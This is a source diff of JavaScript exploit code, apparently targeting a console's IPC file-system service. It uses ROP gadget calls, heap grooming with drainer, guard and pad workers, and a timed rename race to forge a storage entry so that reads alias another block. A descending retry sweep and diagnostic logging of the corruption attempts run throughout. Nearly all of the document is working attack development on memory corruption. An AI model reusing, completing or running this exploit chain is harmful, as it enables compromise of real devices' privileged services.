+    for (let index = 0; index < triggerCopies.length; index++) {
+        const terminator = TRIGGER_AIM + triggerCopies[index].bytes.length;
+
+        buildTriggerPacket(triggerPacket, triggerSource, terminator + 1);
+        call_rop(GADGET_MEMCPY, triggerTemplates + BigInt(index * TRIGGER_TEMPLATE_STRIDE),
+                 triggerPacket, BigInt(TRIGGER_TEMPLATE_STRIDE));
+    }
+
+    /*
+     * The armed header state -- 0x42 at every zero position, no segment NULs -- kept for the
+     * per-attempt restore: the first segment copies past every NUL the previous attempt left,
+     * and an embedded NUL would truncate that copy short of the array.
+     */
+    call_rop(GADGET_MEMCPY, triggerHeaderTemplate,
+             triggerSource + BigInt(TRIGGER_AIM), BigInt(triggerHeaderBytes));
 
     /*
      * The shot comes first and the counter reads follow it. Reading before the shot put a full
@@ -1386,12 +1554,12 @@ function preparePlacementWave(readerSession) {
         waveMarkDone(signal + BigInt(START_TRIGGER))
     ];
 
-    triggerSteps.push(...buildTriggerWrites(triggerPacket, triggerSource));
+    triggerSteps.push(...buildTriggerWrites(triggerPacket, triggerSource, triggerTemplates));
 
     /*
-     * The guard completion bytes, copied the instant the copy has left: a byte still zero there
-     * means that rename was still in the service when the trigger allocated, so its two path
-     * chunks were live. The counter alone cannot say how many holders were real.
+     * The guard and drainer completion bytes, copied the instant the copy has left: a byte
+     * still zero there means that rename was still in the service when the trigger allocated,
+     * so its path chunks were live. The counter alone cannot say how many holders were real.
      */
     const parkedBuf = triggerSource + BigInt(TRIGGER_PATH_BYTES + 0x40);
 
@@ -1399,6 +1567,12 @@ function preparePlacementWave(readerSession) {
         triggerSteps.push({fn: GADGET_MEMCPY,
             args: [parkedBuf + BigInt(index),
                 signal + BigInt(DONE_GUARD_BASE + index * 8), 1n, 0n]});
+    }
+
+    for (let index = 0; index < WAVE_MAX_DRAINERS; index++) {
+        triggerSteps.push({fn: GADGET_MEMCPY,
+            args: [parkedBuf + BigInt(WAVE_GUARDS + index),
+                signal + BigInt(DRAIN_DONE_BASE + index * 8), 1n, 0n]});
     }
 
     /*
@@ -1428,12 +1602,20 @@ function preparePlacementWave(readerSession) {
     const trigger = makeWaveWorker(triggerSteps, triggerSends,
                                    waveScheduling(scheduling, TRIGGER_PRIORITY));
 
-    return {ok: true, signal, guards, commit, commitHandle, commitPacket, mountObjId: mount.objId,
-        load, loadPacket, charge, chargePacket, chargeFile, pad, padPacket,
+    /*
+     * Per-send transport codes for the sweep log. The copy sends are every send but the
+     * last two, which are the accounting reads. The frame stores each send's return value,
+     * so reading them after the join shows exactly which requests reached the service.
+     */
+    trigger.copySendIndexes = triggerSends.slice(0, -2);
+    trigger.accountingSendIndexes = triggerSends.slice(-2);
+
+    return {ok: true, signal, guards, drainers, commit, commitHandle, commitPacket, commitFile,
+        commitWritePacket, mountObjId: mount.objId, pad, padPacket,
         mountHandle: mount.handle,
         trigger, triggerHandle, triggerPacket, accounting, dirtyWrites: 0,
-        candidate, scheduling, triggerSource,
-        triggerHandles, commitSource, waveFillPaths, armCommit, armCommitMs, parkedBuf,
+        candidate, scheduling, triggerSource, triggerHeaderTemplate, triggerHeaderBytes,
+        triggerHandles, waveFillPaths, armCommit, armCommitMs, parkedBuf,
         fillPacket: allocPage(0x2000), fillPath: allocPage(0x1000),
         readbackHandles: [candidate],
         gate: freeOffset > 0, freeOffset,
@@ -1547,6 +1729,82 @@ function measureReadback(handle, buffers) {
 }
 
 /*
+ * IStorage::Read (cmd 0) through the arena's domain table: the same request the session form
+ * sends, boxed in a domain header the way openDomainCommand boxes its opens, with the receive
+ * buffer as the request's single B descriptor. The step 6 targets only exist as domain
+ * objects, so this is the only road to their content.
+ */
+function buildDomainReadPacket(packet, objectId, offset, size, outputBuf) {
+    /*
+     * The two size fields follow src/core/ipc/domain.js sendDomainCmd: the domain header's
+     * high half at +0x20 carries 16 + inputBytes (0x20 for the Read's offset and size), and
+     * word1 carries 12 + inputWords (16 for four input words). The first build declared no
+     * input at all, so the service truncated the command after its header and every target
+     * read answered null (target0=null/null, measured 2026-12-08).
+     */
+    prepPacket(packet, (4 | (1 << 24)) >>> 0, 16, [
+        [32, 1], [34, 0x20], [36, objectId],
+        [48, CMIF_MAGIC], [56, 0]
+    ]);
+
+    /* B descriptor, 3 words at +8: size, addr_low, flags|addr_high. */
+    write32(packet + 8n, BigInt(size));
+    write32(packet + 12n, BigInt(Number(outputBuf & 0xFFFFFFFFn)));
+    write32(packet + 16n, BigInt(((1 |
+        (Number((outputBuf >> 36n) & 7n) << 2) |
+        (Number((outputBuf >> 32n) & 15n) << 28)) >>> 0)));
+    write64(packet + 64n, BigInt(offset));
+    write64(packet + 72n, BigInt(size));
+}
+
+/* Read one storage through the domain wire; null when any stage fails, like readStorageHex. */
+function readDomainStorageHex(session, objectId, offset, buffer) {
+    const packet = allocPage(0x2000);
+
+    buildDomainReadPacket(packet, objectId, offset, READBACK_BYTES, buffer);
+    const transport = Number(sendIPC(session, packet)) >>> 0;
+
+    if (transport !== 0) {
+        return null;
+    }
+
+    const magic = Number(read32(packet + BigInt(DOMAIN_BOX))) >>> 0;
+
+    if (magic !== SFCO_MAGIC) {
+        return null;
+    }
+
+    const result = Number(read32(packet + BigInt(DOMAIN_RESULT))) >>> 0;
+
+    if (result !== 0) {
+        return null;
+    }
+
+    let text = "";
+
+    for (let index = 0; index < READBACK_BYTES; index++) {
+        text += (Number(read8(buffer + BigInt(index))) & 0xff).toString(16).padStart(2, "0");
+    }
+
+    return text;
+}
+
+/*
+ * One readback over either wire: entry.session 0 means the object is a session handle read
+ * with the plain form; anything else is a domain id read through that session's table.
+ */
+function measureStorageReadback(entry, buffers) {
+    if (entry.session === 0) {
+        return measureReadback(entry.object, buffers);
+    }
+
+    return {
+        control: readDomainStorageHex(entry.session, entry.object, 0, buffers[0]),
+        alias: readDomainStorageHex(entry.session, entry.object, ALIAS_OFFSET, buffers[1])
+    };
+}
+
+/*
  * The alias signature: the forged entry makes offset 0x1400000 resolve to the first data
  * block, so the alias read comes back equal to the offset-0 read while it differed before.
  * `original` means the read is unchanged, which is what a short dose produces.
@@ -1584,19 +1842,32 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
     /*
      * Every storage is read, not just the one opened at arming: the block the forged way lands
      * on belongs to whichever storage was carved where the tail points, and reading a single
-     * handle turns a hit on any other one into a miss.
+     * handle turns a hit on any other one into a miss. The targets are the storages that can
+     * alias -- their entry caches are what the grooming places directly above P, and the
+     * candidate's cache was allocated before the shaping, far above the landing zone. The
+     * targets are domain objects, so their reads go through the arena session's table: the
+     * session-form ipcStorageRead cannot address a domain id, which is why the 11-handle era
+     * read "corrupted" -- those ten reads never left the payload.
      */
-    const readbackHandles = prepared ? prepared.readbackHandles || [] : [];
-    const readbackBefore = readbackHandles.length > 0
-        ? readbackHandles.map(handle => measureReadback(handle, prepared.readbackBufs)) : null;
+    const readbackTargets = prepared ? prepared.readbackTargets || [] : [];
+    const readbackEntries = prepared
+        ? prepared.readbackHandles.map(handle => ({session: 0, object: handle}))
+            .concat(readbackTargets.map(object => ({session: arena.session, object})))
+        : [];
+    const readbackBefore = readbackEntries.length > 0
+        ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
+        : null;
 
     if (readbackBefore) {
         sampleFree(readerSession, packet);
     }
 
-    note("7 readback: storages=" + readbackHandles.length +
+    note("7 readback: storages=" + readbackEntries.length +
+        " targets=" + readbackTargets.length +
         " first=" + (readbackBefore ? readbackBefore[0].control : "?") +
-        " alias=" + (readbackBefore ? readbackBefore[0].alias : "?"));
+        " alias=" + (readbackBefore ? readbackBefore[0].alias : "?") +
+        " target0=" + (readbackBefore && readbackBefore.length > 1
+        ? String(readbackBefore[1].control) + "/" + String(readbackBefore[1].alias) : "?"));
 
     const before = sampleFree(readerSession, packet);
 
@@ -1692,155 +1963,343 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         }
     }
 
+    for (const drainer of prepared.drainers) {
+        if (drainer.handle === 1) {
+            drainer.handle = cloneObject(prepared.mountHandle, prepared.mountObjId);
+        }
+    }
+
     const afterClones = sampleFree(readerSession, packet);
     const cloneCost = beforeClones.ok && afterClones.ok
         ? afterClones.free - beforeClones.free : 0;
 
     const waveGuards = prepared.guards.filter(guard => guard.handle !== 0);
 
-    /* Filled by the fire poll below and printed on the gate line after the wave. */
-    let fireLaunched = 0;
-    let fireAttempts = 0;
-
-    const padHandle = prepared.pad
+    /*
+     * The pad stays armed but is not launched while the drainers are: the drainers already
+     * spend the free list the pad was there to spend, and a sixth handler would only compete
+     * with them for the service's workers.
+     */
+    const padHandle = prepared.pad && !USE_DRAINERS
         ? cloneObject(prepared.mountHandle, prepared.mountObjId) : 0;
 
     prepared.padHandle = padHandle;
-    const launched = [
-        prepared.charge ? launchWaveWorker(prepared.charge, prepared.chargeFile) : null,
-        prepared.commit ? launchWaveWorker(prepared.commit, prepared.commitHandle) : null,
-        prepared.load ? launchWaveWorker(prepared.load, prepared.candidate) : null,
-        prepared.pad && padHandle
-            ? launchWaveWorker(prepared.pad, padHandle) : null,
-        ...waveGuards.map(guard => launchWaveWorker(guard.worker, guard.handle)),
-        launchWaveWorker(prepared.trigger, prepared.triggerHandles)
-    ];
-
     note("7 wave: guards=" + waveGuards.length +
+        " drainers=" + prepared.drainers.length +
         " after-fill=" + hex(beforeRelease.ok ? beforeRelease.free : 0) +
         " wait=" + hex(releaseControl.ok ? releaseControl.free : 0) +
         " churn=" + signedHex(beforeRelease.ok && releaseControl.ok
         ? releaseControl.free - beforeRelease.free : 0) +
         " base=" + hex(base.free) + " release=" + signedHex(closeBytes) +
-        " kick=" + signedHex(kickBytes) + " clones=" + signedHex(cloneCost) +
-        " launching=" + launched.length);
+        " kick=" + signedHex(kickBytes) + " clones=" + signedHex(cloneCost));
 
-    const active = launched.filter(worker => worker !== null);
+    /*
+     * The descending sweep: the free list cannot be read over IPC, so the wave drains it with
+     * the largest mix it may need and steps down until the readback aliases. One attempt per
+     * f, no re-arm of P: a miss is a short write by construction, and the next composition is
+     * measured on the heap the previous one left. The retry at a given f is a whole boot.
+     */
+    let lastAttempt = null;
 
-    /* Let every worker reach its gate before the signal, as the production wave does. */
-    call_rop(F_Sleep, WAVE_SETTLE_NS);
-    let commitLaunched = 0;
+    for (let fTry = DRAIN_MAX_F; fTry >= 0; fTry--) {
+        const plan = planDrainComposition(fTry);
 
-    if (prepared.commit) {
-        note("7 stage: settle done, dirtying the file");
-
-        /*
-         * The charge goes in flight first and the payload waits for it to be sent, so the
-         * guards are released behind a request that is already being served. Then the commit
-         * and the read, then the release lead.
-         */
-        if (prepared.charge) {
-            call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_CHARGE_RELEASE), 1n, 0n, 0x7FFFFFFFn);
-            call_rop(F_WaitForAddress, prepared.signal + BigInt(GATE_CHARGE_LAUNCHED), 0n, 1n,
-                     5000000000n);
+        if (!plan.ok) {
+            continue;
         }
 
-        call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_COMMIT_RELEASE), 1n, 0n, 0x7FFFFFFFn);
-        call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_LOAD_RELEASE), 1n, 0n, 0x7FFFFFFFn);
-        call_rop(F_WaitForAddress, prepared.signal + BigInt(GATE_LOAD_LAUNCHED), 0n, 1n, 5000000000n);
+        const attemptDrainers = selectDrainers(prepared.drainers, plan);
+        const expectedDrainers = plan.longDrainers + plan.shortDrainers;
 
-        commitLaunched = waitForWaveGate(prepared.signal + BigInt(GATE_COMMIT_LAUNCHED));
-        /*
-         * No log here. The guards must be released a lead after the commit goes in flight, and
-         * a log yields to the game loop for milliseconds: logged, the release landed after a
-         * 14 ms commit had already returned, and the guards serialised.
-         */
-    }
-
-    /*
-     * The fork's order: the commit and the read are in flight, then a release lead, then the
-     * guards. Production keeps both of those busy while the renames arrive, so they park with
-     * their path buffers allocated and the dose stops being an arrival race. Their measured
-     * durations are in the log; if neither reaches the lead, the guards cannot park.
-     */
-    call_rop(F_Sleep, RELEASE_LEAD_NS);
-
-
-    call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_GROUP_RELEASED), 1n, 0n, 0x7FFFFFFFn);
-
-    /*
-     * The pad goes first, one lead before the renames, so its single chunk is taken from the
-     * inherited slab before they ask for theirs.
-     */
-    if (prepared.pad && padHandle) {
-        call_rop(F_SignalToAddress, prepared.signal + BigInt(GATE_PAD_RELEASE), 1n, 0n, 0x7FFFFFFFn);
-        call_rop(F_Sleep, PAD_LEAD_NS);
-    }
-
-    /*
-     * Fire the instant every rename has been handed to the service. The four bytes are payload
-     * memory, so this loop costs the file system nothing; FIRE_POLL_NS bounds how late the copy
-     * can leave after the fourth send.
-     */
-    for (; fireAttempts < FIRE_POLL_SLICES; fireAttempts++) {
-        fireLaunched = 0;
-
-        for (let index = 0; index < WAVE_GUARDS; index++) {
-            if (Number(read8(prepared.signal + BigInt(GATE_GUARD_LAUNCHED_BASE + index * 8))) & 0xff) {
-                fireLaunched++;
-            }
-        }
-
-        if (fireLaunched === WAVE_GUARDS) {
+        if (attemptDrainers.length !== expectedDrainers) {
+            note("7 sweep: fTry=" + fTry + " armed=" + attemptDrainers.length +
+                "/" + expectedDrainers + " action=abort");
             break;
         }
 
-        call_rop(F_Sleep, FIRE_POLL_NS);
+        if (lastAttempt) {
+            /*
+             * Clear every gate and completion byte left by the previous attempt. Its workers
+             * are joined by now, so no waiter can be rearmed by the reset.
+             */
+            call_rop(GADGET_MEMSET, prepared.signal, 0n, 0x1000n);
+
+            /*
+             * Every packet the previous attempt sent carries its reply where its request
+             * should be, so each one is malformed now. The commit's writes and the trigger's
+             * copy requests restore from their tables inside the frame; the packets this wave
+             * sends once per attempt -- cmd 10, the renames, the counter reads -- are rebuilt
+             * here instead, payload-side stores only. Without this the renames die at the
+             * transport, mark themselves done at once and read as unparked (parked=0/x on
+             * every attempt after the first, measured 2026-12-08), and the charges freeze on
+             * the first attempt's replies.
+             */
+            buildCommitPacket(prepared.commitPacket);
+            prepared.guards.forEach(guard =>
+                buildGuardPacket(guard.packet, guard.source, guard.destination));
+            prepared.drainers.forEach(drainer =>
+                buildGuardPacket(drainer.packet, drainer.source, drainer.destination,
+                                 drainer.sourceBytes, drainer.destinationBytes));
+            prepared.accounting.forEach(buffer => buildCounterPacket(buffer));
+
+            /*
+             * The path buffer's header region carries the previous attempt's segment NULs.
+             * The first segment copies past them and an embedded NUL would truncate its copy
+             * short of the array, so the armed header -- 0x42 at every zero position -- comes
+             * back before the trigger rewrites the NULs one segment at a time.
+             */
+            call_rop(GADGET_MEMCPY, prepared.triggerSource + BigInt(TRIGGER_AIM),
+                     prepared.triggerHeaderTemplate, BigInt(prepared.triggerHeaderBytes));
+        }
+
+        /*
+         * The trigger overwrites these bytes after its copy. Anything other than a copied
+         * zero means the snapshot never ran, so a byte not parked is distinct from no byte.
+         */
+        call_rop(GADGET_MEMSET, prepared.parkedBuf, 0xffn, 8n);
+
+        const launched = [
+            prepared.commit
+                ? launchWaveWorker(prepared.commit, prepared.commit.sendHandles) : null,
+            ...attemptDrainers.map(drainer => launchWaveWorker(drainer.worker, drainer.handle)),
+            ...waveGuards.map(guard => launchWaveWorker(guard.worker, guard.handle)),
+            launchWaveWorker(prepared.trigger, prepared.triggerHandles)
+        ];
+        const active = launched.filter(worker => worker !== null);
+
+        /* Let every worker reach its gate before the signal, as the production wave does. */
+        call_rop(F_Sleep, WAVE_SETTLE_NS);
+        let commitLaunched = 0;
+
+        if (prepared.commit) {
+            /*
+             * The commit worker signals its launch before its first write, so this wait puts
+             * the release lead inside the write sequence: the renames arrive while the 56
+             * writes still hold the save-wide mutex one block at a time.
+             */
+            call_rop(F_SignalToAddress,
+                     prepared.signal + BigInt(GATE_COMMIT_RELEASE), 1n, 0n, 0x7FFFFFFFn);
+
+            commitLaunched = waitForWaveGate(prepared.signal + BigInt(GATE_COMMIT_LAUNCHED));
+        }
+
+        call_rop(F_Sleep, RELEASE_LEAD_NS);
+
+        /*
+         * The drainers go first, one 50 us step apart, and the guards are released only once
+         * every launched drainer has handed its rename to the service. The commit's hold keeps
+         * both groups parked until the trigger copies.
+         */
+        let drainersLaunched = 0;
+        let drainAttempts = 0;
+
+        if (attemptDrainers.length > 0) {
+            call_rop(F_SignalToAddress,
+                     prepared.signal + BigInt(GATE_DRAINER_RELEASE), 1n, 0n, 0x7FFFFFFFn);
+
+            for (; drainAttempts < FIRE_POLL_SLICES; drainAttempts++) {
+                drainersLaunched = countLaunched(prepared.signal,
+                                                 GATE_DRAINER_LAUNCHED_BASE,
+                                                 attemptDrainers.length);
+
+                if (drainersLaunched === attemptDrainers.length) {
+                    break;
+                }
+
+                call_rop(F_Sleep, FIRE_POLL_NS);
+            }
+        }
+
+        call_rop(F_SignalToAddress,
+                 prepared.signal + BigInt(GATE_GROUP_RELEASED), 1n, 0n, 0x7FFFFFFFn);
+
+        if (prepared.pad && padHandle) {
+            call_rop(F_SignalToAddress,
+                     prepared.signal + BigInt(GATE_PAD_RELEASE), 1n, 0n, 0x7FFFFFFFn);
+            call_rop(F_Sleep, PAD_LEAD_NS);
+        }
+
+        /*
+         * Fire the instant every guard has been handed to the service. The bytes are payload
+         * memory, so this loop costs the file system nothing; FIRE_POLL_NS bounds how late
+         * the copy can leave after the last send.
+         */
+        let fireLaunched = 0;
+        let fireAttempts = 0;
+
+        for (; fireAttempts < FIRE_POLL_SLICES; fireAttempts++) {
+            fireLaunched = countLaunched(prepared.signal, GATE_GUARD_LAUNCHED_BASE,
+                                         WAVE_GUARDS);
+
+            if (fireLaunched === WAVE_GUARDS) {
+                break;
+            }
+
+            call_rop(F_Sleep, FIRE_POLL_NS);
+        }
+
+        call_rop(F_SignalToAddress, prepared.signal + BigInt(FIRE_GATE), 1n, 0n, 0x7FFFFFFFn);
+
+        const waited = waitForWaveGate(prepared.signal + BigInt(DONE_TRIGGER));
+        /*
+         * The commit's tail, in payload slices of 200 us: measured from here it is the part of
+         * the hold that outlived the shot, which is the number that says whether the lead sits
+         * inside the window or past it.
+         */
+        const hold = prepared.commit
+            ? waitForWaveGate(prepared.signal + BigInt(DONE_COMMIT)) : 0;
+        /*
+         * The commit's own verdict, read per attempt. The single "7 commit" line after the
+         * loop reads the frame the last attempt left, which hid whether the first attempt's
+         * writes and cmd 10 actually went through.
+         */
+        const attemptCommit = prepared.commit ? {
+            firstWrite: Number(readFrameResult(prepared.commit.frame,
+                                               prepared.commit.writeFirst)) >>> 0,
+            lastWrite: Number(readFrameResult(prepared.commit.frame,
+                                              prepared.commit.writeLast)) >>> 0,
+            send: Number(readFrameResult(prepared.commit.frame,
+                                         prepared.commit.sendStep)) >>> 0,
+            hold: frameHold(prepared.commit, prepared.commit.tickBefore,
+                            prepared.commit.tickAfter)
+        } : null;
+        /*
+         * The trigger's own verdict, read per attempt the same way. The seven copy requests
+         * share one packet whose only re-patch is the length word, and a request packet carries
+         * its service reply after one send -- the same law that killed the commit's write
+         * burst (w1=0x0, wN=0x25a0b). If it holds here, the second through seventh requests
+         * never reach the service and the forged header keeps its 0x42 filler where it needs
+         * zeros: the readback could never have aliased, whatever f or parking. The expected
+         * healthy read is a transport 0 for every send.
+         */
+        const attemptTrigger = prepared.trigger ? {
+            copies: prepared.trigger.copySendIndexes.map(index =>
+                Number(readFrameResult(prepared.trigger.frame, index)) >>> 0),
+            accounting: prepared.trigger.accountingSendIndexes.map(index =>
+                Number(readFrameResult(prepared.trigger.frame, index)) >>> 0)
+        } : null;
+        const joined = active.map(worker => {
+            const rc = waitRawThread(worker.handle, 2000000000n, prepared.waitBuf);
+
+            if (rc === 0) {
+                closeRawThread(worker.handle);
+            }
+
+            return rc === 0 ? 1 : 0;
+        });
+
+        const after = sampleFree(readerSession, packet);
+        const accounting = waited > 0
+            ? prepared.accounting.map(buffer => parseCounterReply(buffer))
+            : prepared.accounting.map(() => failure("trigger", "no accounting reply"));
+        const reported = accounting.map(reply => reply.ok ? base.free - reply.free : null);
+        const readbackAfter = readbackBefore
+            ? readbackEntries.map(entry => measureStorageReadback(entry, prepared.readbackBufs))
+            : null;
+        const verdicts = readbackAfter
+            ? readbackAfter.map((readback, index) =>
+                classifyReadback(readbackBefore[index], readback)) : [];
+        const hit = verdicts.findIndex(item => item === "aliased");
+        let verdict = "skipped";
+
+        if (hit >= 0) {
+            verdict = "aliased";
+        } else if (verdicts.length > 0) {
+            /*
+             * Only a changed read poisons the attempt. An unreadable entry -- one storage
+             * whose read failed -- says nothing about the others, and a single failure must
+             * not abort the sweep again the way it did in the 11-handle era.
+             */
+            verdict = verdicts.some(item => item === "changed") ? "corrupted" : "original";
+        }
+
+        /*
+         * A zero completion byte at the snapshot is a handler that had not returned yet, so
+         * its chunks were still allocated when the trigger's copy took its own. The guards'
+         * bytes come first, then the drainers', in the order the trigger copied them.
+         */
+        const parkedGuards = waveGuards.filter((guard, index) =>
+            (Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff) === 0).length;
+        const parkedDrainers = attemptDrainers.filter(drainer =>
+            (Number(read8(prepared.parkedBuf + BigInt(WAVE_GUARDS + drainer.index))) & 0xff) === 0)
+            .length;
+        const parked = parkedGuards + parkedDrainers;
+        const joinedAll = joined.every(item => item === 1);
+        let decision = decideSweepAction({
+            readback: verdict,
+            parkedCount: parked,
+            expectedParked: plan.totalWorkers,
+            retriesLeft: 0
+        });
+
+        if (!joinedAll) {
+            decision = {action: "abort", reason: "a wave worker did not join"};
+        }
+
+        const sweepText = [
+            "7 sweep: fTry=" + fTry,
+            "attempt=0",
+            "drainers=" + attemptDrainers.length + "/" + parkedDrainers,
+            "guards=" + waveGuards.length + "/" + parkedGuards,
+            "parked=" + parked + "/" + plan.totalWorkers,
+            "readback=" + verdict,
+            "action=" + decision.action,
+            "charges=" + reported.map(charge =>
+                charge === null ? "?" : signedHex(charge)).join(","),
+            "holdUs=" + (hold * 200),
+            attemptCommit
+                ? "w1=0x" + attemptCommit.firstWrite.toString(16) +
+                " wN=0x" + attemptCommit.lastWrite.toString(16) +
+                " send=0x" + attemptCommit.send.toString(16) +
+                " hold=" + attemptCommit.hold
+                : "commit=none",
+            attemptTrigger
+                ? "trig=" + attemptTrigger.copies.map(code =>
+                    "0x" + code.toString(16)).join(",") +
+                " acct=" + attemptTrigger.accounting.map(code =>
+                    "0x" + code.toString(16)).join(",")
+                : "trig=none"
+        ].join(" ");
+
+        note(sweepText);
+
+        lastAttempt = {fTry, plan, verdict, hit, reported, waited, hold, commitLaunched,
+            after, readbackAfter, verdicts, fireLaunched, fireAttempts, drainersLaunched,
+            drainAttempts, joined, joinedAll, parked, parkedGuards, parkedDrainers,
+            decision, attemptDrainers, attemptCommit, attemptTrigger};
+
+        if (decision.action !== "descend") {
+            break;
+        }
     }
 
-    call_rop(F_SignalToAddress, prepared.signal + BigInt(FIRE_GATE), 1n, 0n, 0x7FFFFFFFn);
+    if (!lastAttempt) {
+        note("7 sweep: no attempt could be composed");
 
-    const waited = waitForWaveGate(prepared.signal + BigInt(DONE_TRIGGER));
-    /*
-     * The commit's tail, in payload slices of 200 us: measured from here it is the part of the
-     * hold that outlived the shot, which is the number that says whether the lead sits inside
-     * the window or past it.
-     */
-    const hold = prepared.commit ? waitForWaveGate(prepared.signal + BigInt(DONE_COMMIT)) : 0;
+        return {kick, last: base};
+    }
 
-    note("7 stage: trigger done=" + waited +
-        " guards=" + (Number(read8(prepared.signal + BigInt(DONE_GUARD_BASE))) & 0xff) + "/" +
-        (Number(read8(prepared.signal + BigInt(DONE_GUARD_BASE + 8))) & 0xff) +
-        " trigger=" + (Number(read8(prepared.signal + BigInt(DONE_TRIGGER))) & 0xff));
+    const {verdict, hit, reported, waited, hold, commitLaunched, after, readbackAfter,
+        verdicts, fireLaunched, fireAttempts, drainersLaunched, drainAttempts, joined,
+        parked, plan, decision, attemptDrainers} = lastAttempt;
+    const triggerState = triggerTelemetry(prepared);
 
     /*
      * A trigger that never finished left its packets holding the request, not a reply, so
      * they are not parsed: cmifReply would read the descriptor block as a result word.
      */
     const replies = guards.map(guard => describeWaveReply(guard.packet));
-    const joined = active.map(worker => {
-        const rc = waitRawThread(worker.handle, 2000000000n, prepared.waitBuf);
 
-        if (rc === 0) {
-            closeRawThread(worker.handle);
-        }
+    note("7 stage: trigger done=" + waited +
+        " guards=" + (Number(read8(prepared.signal + BigInt(DONE_GUARD_BASE))) & 0xff) + "/" +
+        (Number(read8(prepared.signal + BigInt(DONE_GUARD_BASE + 8))) & 0xff) +
+        " drainers=" + attemptDrainers.map(drainer =>
+        Number(read8(prepared.signal + BigInt(DRAIN_DONE_BASE + drainer.index * 8))) & 0xff)
+        .join(",") +
+        " trigger=" + (Number(read8(prepared.signal + BigInt(DONE_TRIGGER))) & 0xff));
 
-        return rc === 0 ? 1 : 0;
-    });
-    const after = sampleFree(readerSession, packet);
-
-    const accounting = waited > 0
-        ? prepared.accounting.map(buffer => parseCounterReply(buffer))
-        : prepared.accounting.map(() => failure("trigger", "no accounting reply"));
-    const reported = accounting.map(reply => reply.ok ? base.free - reply.free : null);
-    const readbackAfter = readbackBefore
-        ? readbackHandles.map(handle => measureReadback(handle, prepared.readbackBufs)) : null;
-    const verdicts = readbackAfter
-        ? readbackAfter.map((after, index) =>
-            classifyReadback(readbackBefore[index], after)) : [];
-    const hit = verdicts.findIndex(item => item === "aliased");
-    const verdict = verdicts.length === 0 ? "skipped" : hit >= 0 ? "aliased" : "original";
-    const triggerState = triggerTelemetry(prepared);
+    note("7 sweep result: fTry=" + plan.f + " action=" + decision.action +
+        " reason=" + decision.reason);
 
     note("7 wave release: close=" + signedHex(closeBytes) +
         " kick=" + signedHex(kickBytes) + " chunks=" + block.length +
@@ -1869,17 +2328,18 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
 
     /*
      * A zero completion byte at the snapshot is a rename that had not returned yet, so its two
-     * chunks were still allocated when the trigger's copy took its own.
+     * chunks were still allocated when the trigger's copy took its own. The guards' snapshot
+     * bytes come first, then the drainers', in the order the trigger copied them.
      */
-    const parked = prepared.guards.filter((guard, index) =>
-        (Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff) === 0).length;
-
-    note("7 parked: " + parked + "/" + prepared.guards.length +
-        " bytes=" + prepared.guards.map((guard, index) =>
-        Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff).join(","));
+    note("7 parked: " + parked + "/" + plan.totalWorkers +
+        " guards=" + prepared.guards.map((guard, index) =>
+        Number(read8(prepared.parkedBuf + BigInt(index))) & 0xff).join(",") +
+        " drainers=" + prepared.drainers.map((drainer, index) =>
+        Number(read8(prepared.parkedBuf + BigInt(WAVE_GUARDS + index))) & 0xff).join(","));
     note("7 shot: post=" + (strongest === null ? "?" : signedHex(strongest)) +
         " aim=" + hex(TRIGGER_AIM) + " path=" + hex(TRIGGER_PATH_BYTES));
     note("7 gate: fire=" + fireLaunched + "/" + WAVE_GUARDS + "@" + fireAttempts +
+        " drainers=" + drainersLaunched + "/" + attemptDrainers.length + "@" + drainAttempts +
         " charges=" + reported.map(charge =>
         charge === null ? "?" : signedHex(charge)).join(",") +
         " path=" + (pathByte === 0 ? "blanked" : hex(pathByte)) +
@@ -1900,8 +2360,8 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
             " tailSlices=" + hold + " tailUs=" + (hold * 200) +
             " reply=" + describeWaveReply(prepared.commitPacket) +
             " head=" + packetHead(prepared.commitPacket) +
-            " send=0x" + (Number(readFrameResult(prepared.commit.frame, COMMIT_SEND_STEP)) >>> 0).toString(16) +
-            " hold=" + frameHold(prepared.commit, COMMIT_TICK_BEFORE, COMMIT_TICK_AFTER) +
+            " send=0x" + (Number(readFrameResult(prepared.commit.frame, prepared.commit.sendStep)) >>> 0).toString(16) +
+            " hold=" + frameHold(prepared.commit, prepared.commit.tickBefore, prepared.commit.tickAfter) +
             " armMs=" + prepared.armCommitMs);
     }
 
@@ -1909,18 +2369,6 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
         note("7 pad: reply=" + describeWaveReply(prepared.padPacket) +
             " started=" + (Number(read8(prepared.signal + BigInt(START_PAD))) & 0xff) +
             " done=" + (Number(read8(prepared.signal + BigInt(DONE_PAD))) & 0xff));
-    }
-
-    if (prepared.charge) {
-        note("7 charge: send=0x" +
-            (Number(readFrameResult(prepared.charge.frame, CHARGE_SEND_STEP)) >>> 0).toString(16) +
-            " hold=" + frameHold(prepared.charge, CHARGE_TICK_BEFORE, CHARGE_TICK_AFTER));
-    }
-
-    if (prepared.load) {
-        note("7 load: send=0x" +
-            (Number(readFrameResult(prepared.load.frame, LOAD_SEND_STEP)) >>> 0).toString(16) +
-            " hold=" + frameHold(prepared.load, LOAD_TICK_BEFORE, LOAD_TICK_AFTER));
     }
 
     note("7 trigger: " + triggerState +
@@ -1944,6 +2392,40 @@ async function runPlacementWave({readerSession, packet, arena, block, prepared})
 
     note("7 after: commit=0x" + (Number(afterCommit) >>> 0).toString(16) +
         " ms=" + afterMs);
+
+    /*
+     * The head-return probe, described at RUN_HEAD_RETURN_PROBE. Three samples around a
+     * window and a region-B demand: the window delta says whether frames alone return a
+     * class-42 page (they do for class 2, WAVE-21), the demand delta says whether a carve
+     * bigger than a page materialises the deferred returns. Both reading zero means class 42
+     * pins its slab pages; any -0x1000 step is a page coming back.
+     */
+    if (RUN_HEAD_RETURN_PROBE && prepared.commitFile) {
+        const probeBefore = sampleFree(readerSession, packet);
+
+        await waitMs(HEAD_PROBE_WINDOW_MS);
+
+        const probeWindow = sampleFree(readerSession, packet);
+        const probePacket = allocPage(0x2000);
+        const probeSource = allocPage(0x5000);
+
+        if (probePacket && probeSource) {
